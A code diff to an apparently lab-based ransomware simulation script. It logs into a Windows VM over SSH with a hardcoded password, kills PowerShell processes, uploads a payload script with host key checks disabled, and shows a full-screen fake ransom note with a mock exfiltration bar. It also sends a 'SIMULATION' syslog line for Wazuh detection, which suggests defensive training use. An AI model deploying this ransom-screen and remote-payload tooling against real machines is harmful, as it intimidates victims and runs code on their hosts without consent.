@@ -13,6 +13,19 @@ PASSWORD = "CEOPass123!"
 def deploy_windows():
     print("[*] Step 1: Deploying and Triggering Windows VM...")
     
+    print("[*] Cleaning up old Windows tasks and files...")
+    try:
+        clean_ssh = paramiko.SSHClient()
+        clean_ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+        clean_ssh.connect(TARGET_WIN, username=USERNAME, password=PASSWORD, timeout=10)
+        cleanup_ps = "Stop-ScheduledTask -TaskName 'LabSim' -ErrorAction SilentlyContinue; Unregister-ScheduledTask -TaskName 'LabSim' -Confirm:$false -ErrorAction SilentlyContinue; Stop-Process -Name powershell -Force -ErrorAction SilentlyContinue; Remove-Item 'C:\\Windows\\Temp\\PAID.txt' -Force -ErrorAction SilentlyContinue"
+        stdin, stdout, stderr = clean_ssh.exec_command(f"powershell -Command \"{cleanup_ps}\"")
+        stdout.channel.recv_exit_status() 
+        clean_ssh.close()
+        time.sleep(1)
+    except Exception as e:
+        print(f"[-] Warning: Could not complete Windows cleanup: {e}")
+
     print("[*] Uploading payload.ps1 to Windows...")
     scp_cmd = [
         "scp", "-o", "StrictHostKeyChecking=no",
@@ -52,6 +65,7 @@ import tkinter as tk
 import time
 import subprocess
 import threading
+import syslog
 
 def background_exfil():
     for i in range(0, 101, 2):
@@ -65,6 +79,13 @@ def background_exfil():
         exfil_lbl.config(text="Exfiltration Complete. Data staged for release.", fg="red")
     except Exception:
         pass
+
+# --- WAZUH DETECTION: VERBOSE SYSLOG EMISSION ---
+try:
+    syslog.openlog("ransom_sim")
+    syslog.syslog(syslog.LOG_ERR, "SIMULATION: Ransomware payload active. Host IP: 172.16.1.100. Files marked for encryption. Target C2: 172.16.1.102.")
+except Exception:
+    pass
 
 root = tk.Tk()
 root.title("System Locked")
@@ -82,13 +103,12 @@ msg = (
     "To restore your files, you must pay the ransom on the Windows device.\\n\\n"
     "Do not attempt to shut down or restart your computer.\\n"
     "Any attempt to remove the software will result in permanent data loss.\\n\\n"
-    "YOUR UNIQUE ID: 8F4A-99B2-C1D3"
+    "YOUR IP ADDRESS IS: 172.16.1.100"
 )
 
 lbl = tk.Label(root, text=msg, fg="lime", bg="black", font=("Courier", 18, "bold"), justify="center")
 lbl.pack(expand=True, fill='both')
 
-# Large, visible exfiltration text
 exfil_lbl = tk.Label(root, text="Exfiltrating data to remote server: 0%", fg="yellow", bg="black", font=("Courier", 20, "bold"))
 exfil_lbl.pack(side="bottom", pady=30)
 
@@ -163,3 +183,4 @@ if __name__ == "__main__":
     print("=== STARTING CHAIN REACTION ATTACK ===")
     deploy_windows()
     monitor_windows(attack_kali())
+    
